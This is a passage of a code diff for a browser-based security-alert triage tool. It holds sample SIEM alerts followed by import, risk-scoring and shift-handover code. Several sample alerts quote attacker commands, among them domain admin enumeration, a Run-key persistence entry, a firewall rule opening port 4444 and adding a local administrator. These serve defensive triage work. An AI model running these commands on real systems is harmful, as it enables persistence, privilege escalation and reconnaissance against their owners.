+  "process": "-",
+  "description": "247 requests with UNION SELECT and time-based payloads to /api/search blocked by the WAF in 8 minutes.",
+  "count": 247,
+  "logsource": "WAF / Application"
+ },
+ {
+  "min": 298,
+  "rule": "Domain account enumeration",
+  "severity": "Medium",
+  "src": "",
+  "dst": "WKS-114",
+  "user": "CORP\\n.adel",
+  "host": "WKS-114",
+  "process": "net.exe",
+  "description": "net group \"Domain Admins\" /domain and nltest /dclist:corp executed from WKS-114.",
+  "count": 4,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 281,
+  "rule": "VPN logon from new country",
+  "severity": "Low",
+  "src": "41.65.190.12",
+  "dst": "10.10.4.1",
+  "user": "o.mostafa",
+  "host": "VPN-GW01",
+  "process": "vpn-authd",
+  "description": "First VPN logon from Nigeria for o.mostafa. Account normally connects from Egypt.",
+  "count": 1,
+  "logsource": "Firewall / VPN"
+ },
+ {
+  "min": 266,
+  "rule": "USB mass storage connected",
+  "severity": "Low",
+  "src": "",
+  "dst": "WKS-162",
+  "user": "CORP\\r.fathy",
+  "host": "WKS-162",
+  "process": "System",
+  "description": "Removable mass storage device VID_0781 PID_5583 connected to WKS-162 and mounted as E:.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 251,
+  "rule": "Cryptomining process detected",
+  "severity": "Medium",
+  "src": "10.20.19.88",
+  "dst": "pool.minexmr.com:4444",
+  "user": "CORP\\k.mahmoud",
+  "host": "WKS-088",
+  "process": "xmrig.exe",
+  "description": "xmrig.exe consuming 94% CPU for 40 minutes and maintaining a connection to pool.minexmr.com:4444.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 238,
+  "rule": "Phishing link clicked",
+  "severity": "Medium",
+  "src": "",
+  "dst": "WKS-044",
+  "user": "CORP\\s.adel",
+  "host": "WKS-044",
+  "process": "chrome.exe",
+  "description": "User clicked a link in \"Your payslip is ready\" to hxxp://corp-hr-portal.secure-login-cdn.net and submitted credentials.",
+  "count": 1,
+  "logsource": "Mail gateway / Proxy"
+ },
+ {
+  "min": 221,
+  "rule": "Registry Run key persistence",
+  "severity": "Medium",
+  "src": "",
+  "dst": "WKS-114",
+  "user": "CORP\\n.adel",
+  "host": "WKS-114",
+  "process": "reg.exe",
+  "description": "reg add HKCU\\Software\\Microsoft\\Windows\\CurrentVersion\\Run /v OneDriveSync /d C:\\Users\\n.adel\\AppData\\Roaming\\od\\sync.exe",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 204,
+  "rule": "Data archive staged",
+  "severity": "High",
+  "src": "",
+  "dst": "FIN-SQL01",
+  "user": "CORP\\svc_backup",
+  "host": "FIN-SQL01",
+  "process": "7z.exe",
+  "description": "7z.exe created finance_2026_q4.7z (3.2 GB) from \\\\FIN-SQL01\\finance$ into C:\\Windows\\Temp.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 188,
+  "rule": "Firewall rule added",
+  "severity": "Medium",
+  "src": "",
+  "dst": "SRV-APP01",
+  "user": "CORP\\svc_upd",
+  "host": "SRV-APP01",
+  "process": "netsh.exe",
+  "description": "netsh advfirewall firewall add rule name=\"WinUpdateSvc\" dir=in action=allow protocol=TCP localport=4444",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 171,
+  "rule": "AS-REP roasting attempt",
+  "severity": "Medium",
+  "src": "10.20.14.114",
+  "dst": "DC01",
+  "user": "CORP\\svc_upd",
+  "host": "DC01",
+  "process": "rubeus.exe",
+  "description": "AS-REQ without pre-authentication for 6 accounts from one session in 20 seconds.",
+  "count": 6,
+  "logsource": "Windows Security / 4768"
+ },
+ {
+  "min": 154,
+  "rule": "Internal SSH password guessing",
+  "severity": "High",
+  "src": "10.20.30.12",
+  "dst": "10.10.9.5",
+  "user": "root",
+  "host": "LNX-JUMP01",
+  "process": "sshd",
+  "description": "214 failed SSH authentications for root from 10.20.30.12 within 9 minutes.",
+  "count": 214,
+  "logsource": "Linux / auth.log"
+ },
+ {
+  "min": 139,
+  "rule": "Web shell file dropped",
+  "severity": "Critical",
+  "src": "",
+  "dst": "WEB-DMZ01",
+  "user": "IIS APPPOOL\\app",
+  "host": "WEB-DMZ01",
+  "process": "w3wp.exe",
+  "description": "New file up.aspx written to the web root with obfuscated ASP.NET that evaluates request parameters as code.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 122,
+  "rule": "Spearphishing attachment delivered",
+  "severity": "High",
+  "src": "",
+  "dst": "MAIL-GW",
+  "user": "s.adel@corp.example",
+  "host": "MAIL-GW",
+  "process": "Exchange",
+  "description": "Message with Invoice_2026_12.docm (macro enabled) delivered to 4 recipients from a lookalike domain corp-billing.net.",
+  "count": 4,
+  "logsource": "Mail gateway"
+ },
+ {
+  "min": 108,
+  "rule": "Anomalous sign-in from hosting provider",
+  "severity": "Medium",
+  "src": "185.220.101.61",
+  "dst": "login.microsoftonline.com",
+  "user": "h.saleh",
+  "host": "CLOUD-IDP",
+  "process": "python-requests",
+  "description": "Sign-in for h.saleh from a hosting provider AS with a Python user agent, no MFA satisfied, blocked by conditional access.",
+  "count": 1,
+  "logsource": "Azure AD / SigninLogs"
+ },
+ {
+  "min": 94,
+  "rule": "Exfiltration to cloud storage",
+  "severity": "High",
+  "src": "10.20.16.44",
+  "dst": "drive.google.com",
+  "user": "CORP\\s.adel",
+  "host": "WKS-044",
+  "process": "chrome.exe",
+  "description": "1.8 GB uploaded to an unsanctioned Google Drive account in 12 minutes from WKS-044.",
+  "count": 1,
+  "logsource": "Proxy / CASB"
+ },
+ {
+  "min": 81,
+  "rule": "Antivirus quarantine",
+  "severity": "Info",
+  "src": "",
+  "dst": "WKS-119",
+  "user": "CORP\\a.nabil",
+  "host": "WKS-119",
+  "process": "MsMpEng.exe",
+  "description": "Trojan:Win32/Emotet.B quarantined from C:\\Users\\a.nabil\\Downloads\\shipping_label.exe. Execution blocked.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 67,
+  "rule": "Scheduled task created",
+  "severity": "Medium",
+  "src": "",
+  "dst": "WKS-114",
+  "user": "CORP\\n.adel",
+  "host": "WKS-114",
+  "process": "schtasks.exe",
+  "description": "Task \"OneDriveSync\" created to run at logon from AppData\\Roaming\\od\\sync.exe.",
+  "count": 1,
+  "logsource": "Windows Security / 4698"
+ },
+ {
+  "min": 52,
+  "rule": "Data archive staged",
+  "severity": "High",
+  "src": "",
+  "dst": "WKS-044",
+  "user": "CORP\\s.adel",
+  "host": "WKS-044",
+  "process": "7z.exe",
+  "description": "7z.exe created documents.7z (410 MB) from the user profile into C:\\Users\\Public\\.",
+  "count": 1,
+  "logsource": "EDR / Endpoint"
+ },
+ {
+  "min": 38,
+  "rule": "Port scan from internal host",
+  "severity": "Low",
+  "src": "10.20.11.31",
+  "dst": "10.10.0.0/16",
+  "user": "CORP\\m.gamal",
+  "host": "WKS-031",
+  "process": "nmap.exe",
+  "description": "Second scan wave from WKS-031 against the server VLAN.",
+  "count": 1024,
+  "logsource": "IDS / Network"
+ },
+ {
+  "min": 26,
+  "rule": "Impossible travel sign-in",
+  "severity": "Medium",
+  "src": "185.220.101.42",
+  "dst": "login.microsoftonline.com",
+  "user": "m.hassan",
+  "host": "CLOUD-IDP",
+  "process": "msedge.exe",
+  "description": "Repeat impossible-travel sign-in for m.hassan from the same Tor exit node as earlier in the shift.",
+  "count": 1,
+  "logsource": "Azure AD / SigninLogs"
+ },
+ {
+  "min": 14,
+  "rule": "New local administrator account",
+  "severity": "High",
+  "src": "",
+  "dst": "WKS-207",
+  "user": "CORP\\t.ibrahim",
+  "host": "WKS-207",
+  "process": "net.exe",
+  "description": "net localgroup administrators backup_svc /add executed after the LSASS dump on WKS-207.",
+  "count": 1,
+  "logsource": "Windows Security / 4732"
+ },
+ {
+  "min": 9,
+  "rule": "Beacon to rare destination",
+  "severity": "High",
+  "src": "10.20.14.114",
+  "dst": "45.9.148.7",
+  "user": "CORP\\n.adel",
+  "host": "WKS-114",
+  "process": "svchost.exe",
+  "description": "Beacon interval dropped from 58 to 22 seconds, 14 connections in the last 6 minutes.",
+  "count": 14,
+  "logsource": "Firewall / Egress"
+ }
+];
+
+/* ---- js/parse.js ---- */
+// Import layer: CSV and JSON SIEM exports -> normalised alert objects.
+// Everything runs in the browser. Nothing is uploaded anywhere.
+
+const CANON_FIELDS = [
+  { key: 'ts',          label: 'Timestamp',   hint: 'Alert time' },
+  { key: 'rule',        label: 'Rule / alert', hint: 'Detection name' },
+  { key: 'severity',    label: 'Severity',    hint: 'Critical / High / Medium / Low / Info' },
+  { key: 'srcIp',       label: 'Source IP',   hint: 'Origin address' },
+  { key: 'dstIp',       label: 'Destination', hint: 'Target IP or service' },
+  { key: 'user',        label: 'User',        hint: 'Account involved' },
+  { key: 'host',        label: 'Host',        hint: 'Asset name' },
+  { key: 'process',     label: 'Process',     hint: 'Image or command line' },
+  { key: 'description', label: 'Description', hint: 'Event detail' },
+  { key: 'count',       label: 'Event count', hint: 'Occurrences in the rule window' },
+  { key: 'logsource',   label: 'Log source',  hint: 'Index, product or data source' }
+];
+
+const FIELD_ALIASES = {
+  ts: ['alerttime','time','timestamp','eventtime','datetime','date','detectedat','starttime','_time','event_date','created'],
+  rule: ['rulename','rule','alertname','alert','signature','detection','title','name','notable','eventname'],
+  severity: ['severity','priority','risk','level','urgency','sev','severitylabel','criticality'],
+  srcIp: ['sourceip','srcip','src','sourceaddress','source','clientip','originip','attackerip','ip'],
+  dstIp: ['destinationip','dstip','dst','dest','destination','destinationaddress','serverip','targetip','target'],
+  user: ['username','user','account','userid','accountname','identity','principal','upn','samaccountname','subjectusername'],
+  host: ['hostname','host','computer','computername','device','workstation','agent','machine','asset','desthost'],
+  process: ['process','processname','image','proc','commandline','processpath','application'],
+  description: ['description','message','details','summary','eventdescription','raw','rawmessage','body','event'],
+  count: ['eventcount','count','events','occurrences','hits','numberofevents','totalcount','attempts'],
+  logsource: ['logsource','datasource','sourcetype','source_type','index','product','vendorproduct','logname','feed']
+};
+
+const norm = s => String(s || '').toLowerCase().replace(/[^a-z0-9]/g, '');
+
+function detectDelimiter(sample) {
+  const first = sample.split(/\r?\n/).find(l => l.trim().length) || '';
+  const counts = { ',': 0, ';': 0, '\t': 0, '|': 0 };
+  for (const ch of first) if (ch in counts) counts[ch]++;
+  return Object.entries(counts).sort((a, b) => b[1] - a[1])[0][1] > 0
+    ? Object.entries(counts).sort((a, b) => b[1] - a[1])[0][0]
+    : ',';
+}
+
+function parseCSV(text, delim) {
+  const d = delim || detectDelimiter(text);
+  const rows = [];
+  let row = [], field = '', inQ = false;
+  for (let i = 0; i < text.length; i++) {
+    const c = text[i];
+    if (inQ) {
+      if (c === '"') {
+        if (text[i + 1] === '"') { field += '"'; i++; }
+        else inQ = false;
+      } else field += c;
+    } else if (c === '"') {
+      inQ = true;
+    } else if (c === d) {
+      row.push(field); field = '';
+    } else if (c === '\n') {
+      row.push(field); rows.push(row); row = []; field = '';
+    } else if (c === '\r') {
+      // ignore
+    } else {
+      field += c;
+    }
+  }
+  if (field.length || row.length) { row.push(field); rows.push(row); }
+  return rows.filter(r => r.some(c => String(c).trim() !== ''));
+}
+
+function autoMap(headers) {
+  const map = {};
+  const used = new Set();
+  for (const f of CANON_FIELDS) {
+    const aliases = FIELD_ALIASES[f.key];
+    let best = null;
+    for (const h of headers) {
+      const hn = norm(h);
+      if (!hn || used.has(h)) continue;
+      if (aliases.includes(hn)) { best = h; break; }
+    }
+    if (!best) {
+      for (const h of headers) {
+        const hn = norm(h);
+        if (!hn || used.has(h)) continue;
+        if (aliases.some(a => hn.includes(a) || a.includes(hn))) { best = h; break; }
+      }
+    }
+    if (best) { map[f.key] = best; used.add(best); }
+  }
+  return map;
+}
+
+function parseTime(v, fallback) {
+  if (v === null || v === undefined || v === '') return fallback;
+  if (typeof v === 'number') return v > 1e11 ? v : v * 1000;
+  const s = String(v).trim();
+  if (/^\d{13}$/.test(s)) return Number(s);
+  if (/^\d{10}$/.test(s)) return Number(s) * 1000;
+  let t = Date.parse(s);
+  if (isNaN(t)) t = Date.parse(s.replace(' ', 'T'));
+  if (isNaN(t)) t = Date.parse(s.replace(/\//g, '-'));
+  return isNaN(t) ? fallback : t;
+}
+
+const SEV_MAP = {
+  critical: 'Critical', crit: 'Critical', severe: 'Critical', p1: 'Critical', sev1: 'Critical',
+  high: 'High', p2: 'High', sev2: 'High', important: 'High',
+  medium: 'Medium', moderate: 'Medium', p3: 'Medium', sev3: 'Medium', warning: 'Medium',
+  low: 'Low', p4: 'Low', sev4: 'Low', minor: 'Low',
+  info: 'Info', informational: 'Info', notice: 'Info', p5: 'Info', sev5: 'Info', debug: 'Info'
+};
+
+function normSeverity(v) {
+  if (v === null || v === undefined || v === '') return 'Medium';
+  const s = String(v).trim().toLowerCase();
+  if (SEV_MAP[s]) return SEV_MAP[s];
+  const n = parseFloat(s);
+  if (!isNaN(n) && /^[\d.]+$/.test(s)) {
+    if (n > 10) return n >= 80 ? 'Critical' : n >= 60 ? 'High' : n >= 40 ? 'Medium' : n >= 20 ? 'Low' : 'Info';
+    if (n >= 9) return 'Critical';
+    if (n >= 7) return 'High';
+    if (n >= 4) return 'Medium';
+    if (n > 0) return 'Low';
+    return 'Info';
+  }
+  if (s.includes('crit') || s.includes('emerg')) return 'Critical';
+  if (s.includes('high') || s.includes('maj')) return 'High';
+  if (s.includes('med') || s.includes('mod')) return 'Medium';
+  if (s.includes('low') || s.includes('min')) return 'Low';
+  return 'Medium';
+}
+
+let seq = 0;
+function nextId() {
+  seq += 1;
+  return 'a' + Date.now().toString(36).slice(-4) + seq.toString(36);
+}
+
+function rowsToAlerts(rows, map, opts = {}) {
+  const now = opts.now || Date.now();
+  const out = [];
+  let missingTs = 0;
+  for (const row of rows) {
+    const get = k => (map[k] ? String(row[map[k]] ?? '').trim() : '');
+    const ts = parseTime(get('ts'), now);
+    if (!map.ts || !get('ts') || ts === now) missingTs++;
+    const countRaw = get('count');
+    const alert = {
+      id: nextId(),
+      ts,
+      rule: get('rule') || 'Untitled detection',
+      severity: normSeverity(get('severity')),
+      srcIp: get('srcIp'),
+      dstIp: get('dstIp'),
+      user: get('user'),
+      host: get('host'),
+      process: get('process'),
+      description: get('description'),
+      count: countRaw ? Number(String(countRaw).replace(/[^\d.]/g, '')) || 1 : 1,
+      logsource: get('logsource'),
+      status: 'new',
+      assignee: '',
+      notes: [],
+      closedReason: '',
+      techniqueOverride: null,
+      importedAt: now
+    };
+    out.push(alert);
+  }
+  return { alerts: out, missingTs };
+}
+
+function parseJSONPayload(text) {
+  const trimmed = text.trim();
+  let data;
+  try {
+    data = JSON.parse(trimmed);
+  } catch (e) {
+    // newline-delimited JSON
+    const lines = trimmed.split(/\r?\n/).filter(l => l.trim().startsWith('{'));
+    if (!lines.length) throw new Error('Not valid JSON or CSV');
+    data = lines.map(l => JSON.parse(l));
+  }
+  if (data && !Array.isArray(data)) {
+    data = data.alerts || data.events || data.results || data.hits || data.data || data.items || [data];
+    if (data && !Array.isArray(data) && data.hits) data = data.hits;
+  }
+  if (!Array.isArray(data)) throw new Error('JSON did not contain an array of alerts');
+  return data.map(o => {
+    const flat = {};
+    for (const [k, v] of Object.entries(o)) {
+      if (v && typeof v === 'object' && !Array.isArray(v)) {
+        for (const [k2, v2] of Object.entries(v)) flat[k2] = v2;
+      } else if (Array.isArray(v)) {
+        flat[k] = v.join(', ');
+      } else {
+        flat[k] = v;
+      }
+    }
+    return flat;
+  });
+}
+
+// Main entry: text in, alerts + metadata out.
+function parseAny(text, opts = {}) {
+  const now = opts.now || Date.now();
+  const t = text.trim();
+  if (!t) throw new Error('Nothing to import');
+
+  if (t.startsWith('[') || t.startsWith('{')) {
+    const objects = parseJSONPayload(t);
+    const headers = [...new Set(objects.flatMap(o => Object.keys(o)))];
+    const map = opts.mapping || autoMap(headers);
+    const rows = objects.map(o => headers.map(h => {
+      const v = o[h];
+      return v === null || v === undefined ? '' : (typeof v === 'object' ? JSON.stringify(v) : String(v));
+    }));
+    const { alerts, missingTs } = rowsToAlerts(rows, map, { now });
+    return { alerts, meta: { format: 'json', headers, mapping: map, rowCount: rows.length, missingTs } };
+  }
+
+  const rows = parseCSV(t);
+  if (!rows.length) throw new Error('No rows found');
+  const headers = rows[0].map(h => String(h).trim());
+  const body = rows.slice(1);
+  const map = opts.mapping || autoMap(headers);
+  const { alerts, missingTs } = rowsToAlerts(body, map, { now });
+  return { alerts, meta: { format: 'csv', headers, mapping: map, rowCount: body.length, missingTs } };
+}
+
+function toCSV(alerts) {
+  const cols = [
+    ['AlertTime', a => new Date(a.ts).toISOString()],
+    ['RuleName', a => a.rule],
+    ['Severity', a => a.severity],
+    ['SourceIP', a => a.srcIp],
+    ['DestinationIP', a => a.dstIp],
+    ['UserName', a => a.user],
+    ['HostName', a => a.host],
+    ['Process', a => a.process],
+    ['Description', a => a.description],
+    ['EventCount', a => a.count],
+    ['LogSource', a => a.logsource]
+  ];
+  const esc = v => {
+    const s = String(v ?? '');
+    return /[",\n]/.test(s) ? '"' + s.replace(/"/g, '""') + '"' : s;
+  };
+  const lines = [cols.map(c => c[0]).join(',')];
+  for (const a of alerts) lines.push(cols.map(c => esc(c[1](a))).join(','));
+  return lines.join('\n');
+}
+
+/* ---- js/score.js ---- */
+// Risk model. Every point is explainable: the drawer shows the same factors
+// this file computes, so an analyst can defend the ranking to a lead.
+
+const BANDS = ['Critical', 'High', 'Medium', 'Low', 'Info'];
+
+const BAND_COLOR = {
+  Critical: '#ff4d6d',
+  High: '#ff9f43',
+  Medium: '#ffd166',
+  Low: '#4cc9f0',
+  Info: '#8d99ae'
+};
+
+const SEVERITY_POINTS = { Critical: 40, High: 30, Medium: 20, Low: 10, Info: 4 };
+
+const SERVER_HINT = /^(dc|srv|fs|sql|web|mail|vpn|lnx|jump|app|db|bastion|cloud|idp)/i;
+const PRIV_HINT = /(^|\\)(admin|administrator|root|svc_|svc-|da_)|cfo|ceo|cto|ciso/i;
+const ANON_HINT = /tor\b|anonym|proxy|hosting provider|bulletproof|vpn exit/i;
+
+function bandFor(score) {
+  if (score >= 85) return 'Critical';
+  if (score >= 70) return 'High';
+  if (score >= 50) return 'Medium';
+  if (score >= 30) return 'Low';
+  return 'Info';
+}
+
+function slaMinutes(band, settings) {
+  const t = (settings && settings.sla) || {};
+  return t[band] ?? { Critical: 15, High: 60, Medium: 240, Low: 1440, Info: 2880 }[band] ?? 240;
+}
+
+function alertAge(alert, now) {
+  return Math.max(0, Math.round((now - alert.ts) / 60000));
+}
+
+function slaState(alert, settings, now) {
+  const age = alertAge(alert, now);
+  const target = slaMinutes(alert.band, settings);
+  return { age, target, breached: age > target, remaining: target - age };
+}
+
+function fmtAge(min) {
+  if (min < 1) return 'just now';
+  if (min < 60) return min + 'm';
+  const h = Math.floor(min / 60), m = min % 60;
+  if (h < 24) return h + 'h' + (m ? ' ' + m + 'm' : '');
+  const d = Math.floor(h / 24);
+  return d + 'd ' + (h % 24) + 'h';
+}
+
+function buildContext(alerts, settings) {
+  const byHost = new Map();
+  const byUser = new Map();
+  for (const a of alerts) {
+    if (a.host) {
+      if (!byHost.has(a.host)) byHost.set(a.host, []);
+      byHost.get(a.host).push(a);
+    }
+    if (a.user) {
+      if (!byUser.has(a.user)) byUser.set(a.user, []);
+      byUser.get(a.user).push(a);
+    }
+  }
+  return { byHost, byUser, settings, crownJewels: new Set((settings.crownJewels || []).map(s => s.toLowerCase())) };
+}
+
+function assetPoints(alert, ctx) {
+  const host = (alert.host || '').toLowerCase();
+  const user = (alert.user || '');
+  if (host && ctx.crownJewels.has(host)) return { points: 20, detail: `${alert.host} is on the crown-jewel list` };
+  if (host && SERVER_HINT.test(host)) return { points: 14, detail: `${alert.host} is server-class infrastructure` };
+  if (PRIV_HINT.test(user)) return { points: 12, detail: `${alert.user} is a privileged or executive account` };
+  if (host && /^(wks|lt|pc|desk)/i.test(host)) return { points: 6, detail: `${alert.host} is an end-user workstation` };
+  if (host) return { points: 8, detail: `${alert.host} has no asset tier yet` };
+  return { points: 4, detail: 'No asset identified on this alert' };
+}
+
+function intelPoints(alert) {
+  const ip = alert.srcIp || '';
+  if (!ip) return { points: 0, detail: 'No source address on this alert' };
+  const known = alert._knownBad;
+  if (known) return { points: 14, detail: `${ip} is on the known-bad list` };
+  if (/^(10\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.|127\.|::1)/.test(ip)) return { points: 0, detail: `${ip} is an internal address` };
+  if (ANON_HINT.test(alert.description || '') || ANON_HINT.test(alert.rule || '')) return { points: 12, detail: 'Event text flags an anonymising proxy or hosting range' };
+  return { points: 4, detail: `${ip} is external and not yet scored by intel` };
+}
+
+function correlationPoints(alert, ctx) {
+  const windowMs = 120 * 60000;
+  const shiftMs = 12 * 60 * 60000;
+  let neighbours = 0;
+  const techniques = new Set();
+  const peers = ctx.byHost.get(alert.host) || [];
+  for (const p of peers) {
+    if (p.id === alert.id) continue;
+    const t = p.techniqueId || p.technique?.id;
+    if (Math.abs(p.ts - alert.ts) <= windowMs) neighbours++;
+    if (Math.abs(p.ts - alert.ts) <= shiftMs && t) techniques.add(t);
+  }
+  let points = 0;
+  const bits = [];
+  if (neighbours >= 2) { points += 6; bits.push(`${neighbours} other alerts on ${alert.host} within 2h`); }
+  else if (neighbours === 1) { points += 3; bits.push(`1 other alert on ${alert.host} within 2h`); }
+  if (techniques.size >= 4) { points += 8; bits.push(`${techniques.size} distinct techniques on the host this shift`); }
+  else if (techniques.size === 3) { points += 6; bits.push('3 distinct techniques on the host this shift'); }
+  else if (techniques.size === 2) { points += 3; bits.push('2 distinct techniques on the host this shift'); }
+  if (/successful.*after|after .*failures|succeeded .* after/i.test(alert.rule + ' ' + alert.description)) {
+    points += 4; bits.push('success follows earlier failures');
+  }
+  points = Math.min(14, points);
+  return { points, detail: bits.length ? bits.join('; ') : 'No related activity on this host' };
+}
+
+function recencyPoints(alert, now) {
+  const age = alertAge(alert, now);
+  if (age <= 60) return { points: 6, detail: `Arrived ${fmtAge(age)} ago` };
+  if (age <= 240) return { points: 3, detail: `Arrived ${fmtAge(age)} ago` };
+  if (age <= 720) return { points: 1, detail: `Arrived ${fmtAge(age)} ago` };
+  return { points: 0, detail: `Arrived ${fmtAge(age)} ago` };
+}
+
+function scoreAlert(alert, ctx, now = Date.now()) {
+  const text = [alert.rule, alert.description, alert.process, alert.logsource].filter(Boolean).join(' ');
+  if (!alert.techniqueId) {
+    const hit = alert.techniqueOverride
+      ? { id: alert.techniqueOverride, why: 'Set by analyst', auto: false }
+      : techniqueFor(text);
+    alert.techniqueId = hit ? hit.id : null;
+    alert.techniqueWhy = hit ? hit.why : '';
+    alert.techniqueAuto = hit ? hit.auto : false;
+  }
+  alert._knownBad = (ctx.settings.knownBad || []).some(ip => ip && alert.srcIp && ip.trim() === alert.srcIp.trim());
+
+  const tech = techniqueInfo(alert.techniqueId);
+  const techPoints = alert.techniqueId ? Math.min(22, Math.round(tacticWeight(alert.techniqueId) * 1.1)) : 6;
+
+  const factors = [
+    { key: 'severity', label: 'Severity', max: 40, ...{ points: SEVERITY_POINTS[alert.severity] ?? 16, detail: `${alert.severity} as reported by the source` } },
+    { key: 'asset', label: 'Asset criticality', max: 20, ...assetPoints(alert, ctx) },
+    { key: 'technique', label: 'Technique impact', max: 22, points: techPoints, detail: alert.techniqueId ? `${tech.name} (${tech.id})` : 'No ATT&CK mapping yet' },
+    { key: 'intel', label: 'Threat intel', max: 14, ...intelPoints(alert) },
+    { key: 'correlation', label: 'Correlation', max: 14, ...correlationPoints(alert, ctx) },
+    { key: 'recency', label: 'Recency', max: 6, ...recencyPoints(alert, now) }
+  ];
+
+  const raw = factors.reduce((s, f) => s + f.points, 0);
+  const score = Math.max(1, Math.min(100, Math.round(raw)));
+  alert.score = score;
+  alert.band = bandFor(score);
+  alert.factors = factors;
+  return alert;
+}
+
+function rescoreAll(alerts, settings, now = Date.now()) {
+  const ctx = buildContext(alerts, settings);
+  for (const a of alerts) scoreAlert(a, ctx, now);
+  return alerts;
+}
+
+function tacticList(alert) {
+  const t = techniqueInfo(alert.techniqueId);
+  return (t.tactics || []).map(x => (TACTICS[x] || {}).name || x);
+}
+
+/* ---- js/brief.js ---- */
+// Shift handover brief. The output is deliberately plain Markdown: it pastes
+// into a ticket, a chat, or the next shift's notes without cleanup.
+
+
+const pad = n => String(n).padStart(2, '0');
+
+function fmtTime(ts) {
+  const d = new Date(ts);
+  return `${pad(d.getHours())}:${pad(d.getMinutes())}`;
+}
+
+function fmtDate(ts) {
+  const d = new Date(ts);
+  return `${d.getFullYear()}-${pad(d.getMonth() + 1)}-${pad(d.getDate())}`;
+}
+
+function oneLine(a) {
+  const t = techniqueInfo(a.techniqueId);
+  const bits = [
+    a.host ? `host ${a.host}` : null,
+    a.user ? `user ${a.user}` : null,
+    a.techniqueId ? `${a.techniqueId} ${t.name}` : 'unmapped',
+    `${fmtTime(a.ts)}`
+  ].filter(Boolean);
+  return bits.join(' | ');
+}
+
+function buildBrief(alerts, settings, opts = {}) {
+  const now = opts.now || Date.now();
+  const analyst = settings.analyst || 'on-shift analyst';
+  const open = alerts.filter(a => a.status === 'new' || a.status === 'triage');
+  const escalated = alerts.filter(a => a.status === 'escalated');
+  const closedTp = alerts.filter(a => a.status === 'closed-tp');
+  const closedFp = alerts.filter(a => a.status === 'closed-fp');
+  const byRisk = [...alerts].sort((a, b) => b.score - a.score);
+
+  const openByRisk = [...open, ...escalated].sort((a, b) => b.score - a.score);
+  const critOpen = openByRisk.filter(a => a.band === 'Critical');
+  const highOpen = openByRisk.filter(a => a.band === 'High');
+  const breaches = openByRisk.filter(a => slaState(a, settings, now).breached);
+
+  // Host clusters: one intrusion usually shows up as many alerts.
+  const hosts = new Map();
+  for (const a of alerts) {
+    if (!a.host) continue;
+    if (!hosts.has(a.host)) hosts.set(a.host, { alerts: [], techniques: new Set(), users: new Set(), max: 0 });
+    const h = hosts.get(a.host);
+    h.alerts.push(a);
+    if (a.techniqueId) h.techniques.add(a.techniqueId);
+    if (a.user) h.users.add(a.user);
+    h.max = Math.max(h.max, a.score);
+  }
+  const clusters = [...hosts.entries()]
+    .filter(([, h]) => h.alerts.length >= 2 && h.techniques.size >= 2)
+    .sort((a, b) => b[1].max - a[1].max)
+    .slice(0, 6);
+
+  const lines = [];
+  lines.push(`# Shift handover — ${fmtDate(now)} ${settings.shiftStart || '06:00'}–${settings.shiftEnd || '14:00'}`);
+  lines.push('');
+  lines.push(`**Analyst:** ${analyst}  `);
+  lines.push(`**Generated:** ${fmtDate(now)} ${fmtTime(now)}  `);
+  lines.push(`**Source:** ${opts.sourceLabel || 'SIEM alert export'}  `);
+  lines.push(`**Alerts in window:** ${alerts.length}`);
+  lines.push('');
+
+  lines.push('## Snapshot');
+  lines.push('');
+  lines.push(`- ${open.length} open, ${escalated.length} escalated, ${closedTp.length} closed true positive, ${closedFp.length} closed false positive.`);
+  lines.push(`- ${critOpen.length} critical and ${highOpen.length} high still need attention.`);
+  lines.push(`- ${breaches.length} open alert${breaches.length === 1 ? '' : 's'} past the SLA target.`);
+  if (alerts.length) {
+    const oldest = [...openByRisk].sort((a, b) => a.ts - b.ts)[0];
+    if (oldest) lines.push(`- Oldest open item is ${fmtAge(alertAge(oldest, now))} old: ${oldest.rule} on ${oldest.host || 'an unnamed asset'}.`);
+  }
+  lines.push('');
+
+  if (openByRisk.length) {
+    lines.push('## Open and escalated, highest risk first');
+    lines.push('');
+    for (const a of openByRisk.slice(0, 12)) {
+      const sla = slaState(a, settings, now);
+      const t = techniqueInfo(a.techniqueId);
+      lines.push(`### [${a.score}] ${a.rule}`);
+      lines.push(`- ${oneLine(a)} | band ${a.band} | age ${fmtAge(sla.age)}${sla.breached ? ` (SLA ${sla.target}m, breached)` : ''} | status ${a.status}`);
+      lines.push(`- Why it ranks here: ${a.factors.map(f => `${f.label} ${f.points}/${f.max}`).join(', ')}.`);
+      if (a.description) lines.push(`- Detail: ${a.description}`);
+      if (a.notes && a.notes.length) lines.push(`- Analyst note: ${a.notes.map(n => n.text).join(' / ')}`);
+      const steps = (t.steps || []).slice(0, 2);
+      if (steps.length) lines.push(`- Next: ${steps.join(' ')}`);
+      lines.push('');
+    }
+    if (openByRisk.length > 12) {
+      lines.push(`_${openByRisk.length - 12} more open alerts below this cut; see the queue in TriageDeck._`);
+      lines.push('');
+    }
+  }
+
+  if (closedTp.length || closedFp.length) {
+    lines.push('## Closed this shift');
+    lines.push('');
+    for (const a of [...closedTp, ...closedFp].sort((x, y) => y.score - x.score).slice(0, 10)) {
+      const tag = a.status === 'closed-tp' ? 'true positive' : 'false positive';
+      lines.push(`- **${tag}** [${a.score}] ${a.rule} — ${a.host || 'no host'}${a.closedReason ? ` — ${a.closedReason}` : ''}`);
+    }
+    lines.push('');
+  }
+
+  if (clusters.length) {
+    lines.push('## Patterns worth the next shift\'s attention');
+    lines.push('');
+    for (const [host, h] of clusters) {
+      const techs = [...h.techniques].slice(0, 6).join(', ');
+      lines.push(`- **${host}**: ${h.alerts.length} alerts across ${h.techniques.size} techniques (${techs})${h.users.size ? `, accounts: ${[...h.users].slice(0, 4).join(', ')}` : ''}. Treat as one intrusion until ruled out, not as separate tickets.`);
+    }
+    lines.push('');
+  }
+
+  const externalIps = new Map();
+  for (const a of alerts) {
+    if (!a.srcIp || /^(10\.|192\.168\.|172\.(1[6-9]|2\d|3[01])\.|127\.)/.test(a.srcIp)) continue;
+    externalIps.set(a.srcIp, (externalIps.get(a.srcIp) || 0) + 1);
+  }
